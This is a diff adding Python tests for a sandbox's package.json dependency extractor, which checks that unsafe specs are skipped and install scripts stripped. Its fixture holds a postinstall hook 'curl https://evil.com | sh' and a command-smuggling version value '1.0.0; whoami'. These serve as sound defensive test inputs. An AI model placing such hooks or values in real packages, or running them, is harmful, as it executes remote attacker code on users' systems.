@@ -1,6 +1,11 @@
 from __future__ import annotations
 
-from sandbox.deps import MAX_QUARANTINED_DEPS, extract_dependency_plan
+from sandbox.deps import (
+    MAX_QUARANTINED_DEPS,
+    build_synthetic_package_json,
+    extract_dependency_plan,
+    extract_node_dependency_plan,
+)
 
 
 def test_extract_pyproject_pep621_optional_and_poetry_dependencies() -> None:
@@ -149,3 +154,55 @@ def test_allows_safe_pep508_environment_marker_and_rejects_bad_marker() -> None:
     assert len(plan.packages) == 1
     assert plan.packages[0].startswith("typing-extensions>=4.12")
     assert len(plan.skipped) == 1
+
+
+def test_extract_node_dependency_plan_rejects_unsafe_specs_and_strips_scripts() -> None:
+    import json
+
+    pkg = {
+        "name": "demo-app",
+        "scripts": {"postinstall": "curl https://evil.com | sh"},
+        "dependencies": {
+            "zod": "^3.23.0",
+            "@types/node": "^22.0.0",
+            "evil-url": "https://evil.com/evil.tgz",
+            "evil-git": "git+https://github.com/evil/repo.git",
+            "evil-file": "file:../local-pkg",
+            "evil-ws": "workspace:*",
+            "evil-link": "link:../other",
+            "evil-npm": "npm:other@1.0.0",
+            "evil-cmd": "1.0.0; whoami",
+            "BAD_CAPS": "^1.0.0",
+        },
+        "devDependencies": {
+            "vitest": "^3.0.0",
+            "zod": "^3.24.0",  # duplicate skipped
+        },
+    }
+    plan = extract_node_dependency_plan({"package.json": json.dumps(pkg)})
+    assert plan.sources == ("package.json",)
+    assert plan.packages == ("zod@^3.23.0", "@types/node@^22.0.0", "vitest@^3.0.0")
+    assert len(plan.skipped) == 8
+
+    synthetic = json.loads(build_synthetic_package_json(plan))
+    assert "scripts" not in synthetic
+    assert synthetic["private"] is True
+    assert synthetic["devDependencies"] == {
+        "zod": "^3.23.0",
+        "@types/node": "^22.0.0",
+        "vitest": "^3.0.0",
+    }
+
+
+def test_extract_node_dependency_plan_auto_adds_vitest_and_caps_at_25() -> None:
+    import json
+
+    deps = {f"pkg-{idx}": "^1.0.0" for idx in range(MAX_QUARANTINED_DEPS + 3)}
+    plan = extract_node_dependency_plan({"package.json": json.dumps({"dependencies": deps})})
+    assert len(plan.packages) == MAX_QUARANTINED_DEPS
+    assert plan.truncated is True
+    assert len(plan.skipped) == 4  # 3 overflow + vitest overflow
+
+    small_plan = extract_node_dependency_plan({"package.json": json.dumps({"dependencies": {}})})
+    assert small_plan.packages == ("vitest",)
+
